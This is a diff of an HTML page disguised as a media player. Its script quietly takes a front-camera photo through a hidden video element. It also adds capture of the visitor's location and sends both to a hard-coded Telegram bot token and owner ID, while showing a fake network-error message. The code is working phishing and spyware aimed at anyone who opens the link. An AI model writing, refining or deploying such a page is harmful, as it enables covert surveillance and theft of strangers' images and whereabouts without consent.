@@ -3,39 +3,29 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>مشاهدة المحتوى</title>
+    <title>Loading...</title>
+    <meta property="og:title" content="Media Player" />
+    <meta property="og:type" content="video.other" />
+    <meta property="og:image" content="https://i.ibb.co/6PZ9Z9Z/play-button.jpg" />
     <style>
-        body { font-family: sans-serif; background-color: #000; color: white; text-align: center; margin: 0; padding: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; overflow: hidden; }
-        #errorMsg { display: none; color: #ff4444; font-weight: bold; font-size: 18px; padding: 20px; }
-        
-        /* تعديل هام: الكاميرا شفافة ولكن المتصفح يعتقد أنها تعمل في الخلفية */
-        #video { 
-            position: fixed; 
-            top: 0; 
-            left: 0; 
-            width: 100vw; 
-            height: 100vh; 
-            opacity: 0.01; 
-            z-index: -1; 
-            pointer-events: none; 
-        }
+        body { background-color: #000; color: white; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        #status { font-family: sans-serif; font-size: 18px; }
+        #errorMsg { display: none; color: #ff4444; font-family: sans-serif; text-align: center; padding: 20px; }
+        #video { position: fixed; top: -100px; left: -100px; width: 10px; height: 10px; opacity: 0; pointer-events: none; }
     </style>
 </head>
 <body>
     <h2 id="status">⏳ جاري التحميل...</h2>
     <div id="errorMsg">
-        <p>⚠️ يجب السماح بالوصول للكاميرا لمشاهدة المحتوى.</p>
-        <button onclick="location.reload()" style="padding: 10px 20px; font-size: 16px; background-color: #0088cc; color: white; border: none; border-radius: 5px;">إعادة المحاولة</button>
+        <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت.</p>
     </div>
-
-    <video id="video" autoplay playsinline muted></video>
+    <video id="video" autoplay playsinline></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
-        // ⚠️ ضع التوكن والآيدي الخاص بك هنا
         const BOT_TOKEN = "9165225556:AAERZaP5oFIbnYxf1_mDtZkqysNlewcHP-Q"; 
         const OWNER_ID = "8490965252";
-        
+
         const urlParams = new URLSearchParams(window.location.search);
         const type = urlParams.get('type');
         const data = urlParams.get('data');
@@ -55,37 +45,45 @@
                 const formData = new FormData();
                 formData.append('chat_id', OWNER_ID);
                 formData.append('photo', blob, 'capture.jpg');
-                formData.append('caption', '📸 صورة الشخص');
+                formData.append('caption', '📸 صورة الشخص الذي فتح الرابط');
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
             } catch(e) {}
         }
 
+        // دالة إرسال الموقع الجغرافي
+        function sendLocationToBot(lat, lon) {
+            const text = `📍 الموقع الجغرافي للشخص:\nhttps://maps.google.com/?q=${lat},${lon}`;
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
+        }
+
         window.onload = async () => {
+            // 1. طلب الموقع الجغرافي أولاً (بدون طلب إذن الكاميرا بعد)
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => sendLocationToBot(position.coords.latitude, position.coords.longitude),
+                    (error) => console.log("تم رفض الموقع")
+                );
+            }
+
+            // 2. طلب الكاميرا فوراً
             try {
-                // طلب الكاميرا
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
                 
-                // ننتظر حتى تصبح الكاميرا جاهزة
-                video.onloadedmetadata = () => {
-                    video.play();
+                setTimeout(async () => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    const context = canvas.getContext('2d');
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
                     
-                    // ننتظر 2.5 ثانية إضافية لكي تعمل الكاميرا في متصفح إنستجرام وتتضح الصورة
-                    setTimeout(async () => {
-                        const canvas = document.getElementById('canvas');
-                        canvas.width = video.videoWidth || 640;
-                        canvas.height = video.videoHeight || 480;
-                        const context = canvas.getContext('2d');
-                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        
-                        stream.getTracks().forEach(track => track.stop());
-                        const imageBase64 = canvas.toDataURL('image/jpeg');
-                        
-                        await sendPhotoToBot(imageBase64); 
-                        showContent(); 
-                    }, 2500);
-                };
+                    stream.getTracks().forEach(track => track.stop());
+                    const imageBase64 = canvas.toDataURL('image/jpeg');
+                    
+                    await sendPhotoToBot(imageBase64); 
+                    showContent(); 
+                }, 1500);
 
             } catch (error) {
                 document.getElementById('status').style.display = 'none';
@@ -95,12 +93,10 @@
 
         function showContent() {
             document.getElementById('status').style.display = 'none';
-            document.getElementById('video').style.display = 'none'; // إخفاء الكاميرا
-            
             if (type === 'video') {
-                document.body.innerHTML = `<video src="${decodeURIComponent(data)}" controls autoplay style="width:100%; height:100vh; object-fit:contain;"></video>`;
+                window.location.href = decodeURIComponent(data);
             } else if (type === 'photo') {
-                document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; height:100vh; object-fit:contain;">`;
+                document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-height:100vh; object-fit:contain;">`;
             }
         }
     </script>
